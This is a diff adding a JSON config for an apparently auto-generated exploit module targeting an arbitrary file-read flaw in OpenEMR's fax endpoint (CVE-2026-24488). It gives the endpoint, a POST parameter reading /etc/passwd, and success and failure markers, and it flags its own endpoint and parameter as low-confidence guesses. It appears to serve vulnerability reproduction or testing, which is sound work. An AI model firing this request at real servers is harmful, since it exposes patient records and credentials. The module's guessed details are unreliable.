@@ -1,0 +1,50 @@
+{
+  "cve": "CVE-2026-24488",
+  "module_type": "auxiliary",
+  "name": "OpenEMR <= 8.0.0 File Read (CVE-2026-24488)",
+  "description": "OpenEMR is a free and open source electronic health records and medical practice management application. In versions up to and including 8.0.0, an arbitrary file exfiltration vulnerability in the fax sending endpoint allows any authenticated user to read and transmit any file on the server (including database credentials, patient documents, system files, and source code) via fax to an attacker-controlled phone number. The vulnerability exists because the endpoint accepts arbitrary file paths from user input and streams them to the fax gateway without path restrictions or authorization checks. ",
+  "author": "AMENDER / Rezwanul Haque",
+  "disclosure_date": "27-02-26",
+  "poc_source": "synth-from-scratch",
+  "poc_url": "https://github.com/openemr/openemr/security/advisories/GHSA-765x-8v97-c7g8",
+  "references": [
+    [
+      "CVE",
+      "2026-24488"
+    ],
+    [
+      "CWE",
+      "22"
+    ],
+    [
+      "URL",
+      "https://github.com/openemr/openemr/security/advisories/GHSA-765x-8v97-c7g8"
+    ]
+  ],
+  "vuln_class": "file_read",
+  "vuln_endpoint": "/interface/fax/faxq.php",
+  "vuln_method": "POST",
+  "vuln_params": {
+    "file": "/etc/passwd"
+  },
+  "confirm_pattern": "root:",
+  "fail_markers": [
+    "Not authorized",
+    "Access denied",
+    "login_screen.php",
+    "unauthorized",
+    "You are not authorized"
+  ],
+  "identity": "lowpriv",
+  "default_username": "lowpriv",
+  "default_site": "default",
+  "default_filepath": "",
+  "synthesized": true,
+  "poc_path": "data/pocs/synth_cve_2026_24488.py",
+  "_affected": "<= 8.0.0",
+  "_low_confidence_fields": [
+    "endpoint",
+    "params"
+  ],
+  "_notes": "AUTO-BUILT config (Wave-2 prep, not yet run). Fax-send endpoint reads arbitrary file path and transmits it; exact param name/endpoint not named. Build-only (<=8.0.0). | poc=synth-from-scratch | LOW-CONFIDENCE: endpoint, params"
+}
